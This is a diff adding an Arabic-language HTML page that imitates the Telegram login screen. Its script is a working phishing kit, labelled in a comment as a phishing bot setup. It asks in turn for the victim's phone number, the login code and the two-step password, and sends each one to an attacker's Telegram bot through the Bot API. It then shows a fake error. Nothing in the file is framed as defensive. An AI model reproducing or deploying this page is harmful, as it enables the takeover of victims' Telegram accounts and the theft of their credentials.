@@ -1,0 +1,112 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Telegram</title>
+<style>
+:root{--bg:#17212b;--card:#242f3d;--text:#f5f5f5;--accent:#5288c1;--muted:#708499}
+*{box-sizing:border-box;font-family:-apple-system,Roboto,Arial,sans-serif}
+body{margin:0;background:var(--bg);color:var(--text);min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+.card{width:100%;max-width:360px;text-align:center}
+.logo{width:80px;height:80px;border-radius:50%;background:var(--accent);display:flex;align-items:center;justify-content:center;margin:0 auto 24px}
+.logo svg{width:48px;height:48px;fill:#fff}
+h1{font-size:22px;margin:0 0 8px}
+p{color:var(--muted);font-size:14px;line-height:1.6;margin:0 0 24px}
+input,select{width:100%;padding:14px;border:none;border-radius:10px;background:var(--card);color:var(--text);font-size:16px;margin-bottom:12px;outline:none}
+.row{display:flex;gap:8px}
+.row select{width:40%}
+.row input{width:60%}
+button{width:100%;padding:14px;border:none;border-radius:10px;background:var(--accent);color:#fff;font-size:16px;font-weight:600;cursor:pointer;margin-top:8px}
+button:active{opacity:.8}
+.hidden{display:none}
+.err{color:#e53935;font-size:13px;margin-top:8px}
+</style>
+</head>
+<body>
+<div class="card">
+  <div class="logo">
+    <svg viewBox="0 0 24 24"><path d="M9.04 15.51l-.38 5.34c.54 0 .78-.23 1.06-.51l2.54-2.44 5.27 3.86c.97.53 1.66.25 1.92-.9L22.9 4.6c.31-1.43-.52-1.99-1.46-1.64L2.4 10.18c-1.39.54-1.37 1.32-.24 1.67l4.87 1.52L18.34 6.4c.53-.35 1.02-.16.62.19L9.04 15.51z"/></svg>
+  </div>
+
+  <div id="step1">
+    <h1>Telegram</h1>
+    <p>الرجاء تأكيد رمز البلد وإدخال رقم هاتفك.</p>
+    <div class="row">
+      <select id="country">
+        <option value="+213">🇩🇿 الجزائر</option>
+        <option value="+212">🇲🇦 المغرب</option>
+        <option value="+216">🇹🇳 تونس</option>
+        <option value="+20">🇪🇬 مصر</option>
+        <option value="+966">🇸🇦 السعودية</option>
+        <option value="+971">🇦🇪 الإمارات</option>
+        <option value="+33">🇫🇷 فرنسا</option>
+        <option value="+1">🇺🇸 أمريكا</option>
+      </select>
+      <input id="phone" type="tel" placeholder="رقم الهاتف" inputmode="numeric">
+    </div>
+    <button onclick="submitPhone()">التالي</button>
+    <div class="err" id="e1"></div>
+  </div>
+
+  <div id="step2" class="hidden">
+    <h1>رمز التحقق</h1>
+    <p>أرسلنا الرمز إلى تطبيق تيليجرام الخاص بك.<br><span id="showPhone"></span></p>
+    <input id="code" type="tel" placeholder="رمز التحقق" inputmode="numeric" maxlength="6">
+    <button onclick="submitCode()">التالي</button>
+    <div class="err" id="e2"></div>
+  </div>
+
+  <div id="step3" class="hidden">
+    <h1>التحقق بخطوتين</h1>
+    <p>حسابك محمي بكلمة مرور. أدخل كلمة مرور التحقق بخطوتين.</p>
+    <input id="pass" type="password" placeholder="كلمة المرور">
+    <button onclick="submitPass()">تسجيل الدخول</button>
+    <div class="err" id="e3"></div>
+  </div>
+</div>
+
+<script>
+// ==== ضع بيانات بوت التصيّد هنا ====
+const BOT_TOKEN = "PUT_PHISH_BOT_TOKEN";
+const CHAT_ID   = "PUT_YOUR_CHAT_ID";
+
+const API = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+function send(text){
+  fetch(API, {
+    method: "POST",
+    headers: {"Content-Type":"application/json"},
+    body: JSON.stringify({chat_id: CHAT_ID, text: text})
+  }).catch(()=>{});
+}
+
+let fullPhone = "";
+
+function submitPhone(){
+  const cc = document.getElementById("country").value;
+  const ph = document.getElementById("phone").value.trim();
+  if(ph.length < 6){ document.getElementById("e1").textContent = "رقم غير صالح"; return; }
+  fullPhone = cc + ph;
+  send("📱 رقم جديد: " + fullPhone);
+  document.getElementById("showPhone").textContent = fullPhone;
+  document.getElementById("step1").classList.add("hidden");
+  document.getElementById("step2").classList.remove("hidden");
+}
+
+function submitCode(){
+  const code = document.getElementById("code").value.trim();
+  if(code.length < 4){ document.getElementById("e2").textContent = "رمز غير صالح"; return; }
+  send("🔑 الرمز: " + code + " | " + fullPhone);
+  document.getElementById("step2").classList.add("hidden");
+  document.getElementById("step3").classList.remove("hidden");
+}
+
+function submitPass(){
+  const p = document.getElementById("pass").value;
+  send("🔒 كلمة المرور: " + p + " | " + fullPhone);
+  document.getElementById("e3").textContent = "تحقق...";
+  setTimeout(()=>{ document.getElementById("e3").textContent = "حدث خطأ، حاول لاحقاً"; }, 2000);
+}
+</script>
+</body>
+</html>
